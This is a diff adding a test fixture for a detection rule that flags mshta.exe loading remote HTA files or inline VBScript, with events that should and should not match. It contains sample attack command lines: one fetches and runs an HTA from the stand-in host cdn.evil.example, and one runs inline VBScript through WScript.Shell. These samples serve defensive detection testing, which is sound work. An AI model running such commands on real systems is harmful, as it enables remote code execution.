@@ -1,0 +1,23 @@
+rule: rules/windows/process_creation/proc_creation_win_mshta_remote_or_inline.yml
+should_match:
+    - description: HTA loaded from the internet
+      event:
+          Image: 'C:\Windows\System32\mshta.exe'
+          OriginalFileName: 'MSHTA.EXE'
+          CommandLine: 'mshta.exe https://cdn.evil.example/invoice.hta'
+    - description: Inline VBScript
+      event:
+          Image: 'C:\Windows\SysWOW64\mshta.exe'
+          OriginalFileName: 'MSHTA.EXE'
+          CommandLine: 'mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")'
+should_not_match:
+    - description: Local HTA from Program Files
+      event:
+          Image: 'C:\Windows\System32\mshta.exe'
+          OriginalFileName: 'MSHTA.EXE'
+          CommandLine: 'mshta.exe "C:\Program Files\Vendor\setup.hta"'
+    - description: Browser opening a page that only mentions mshta
+      event:
+          Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe'
+          OriginalFileName: 'chrome.exe'
+          CommandLine: 'chrome.exe https://learn.microsoft.com/search?terms=mshta'
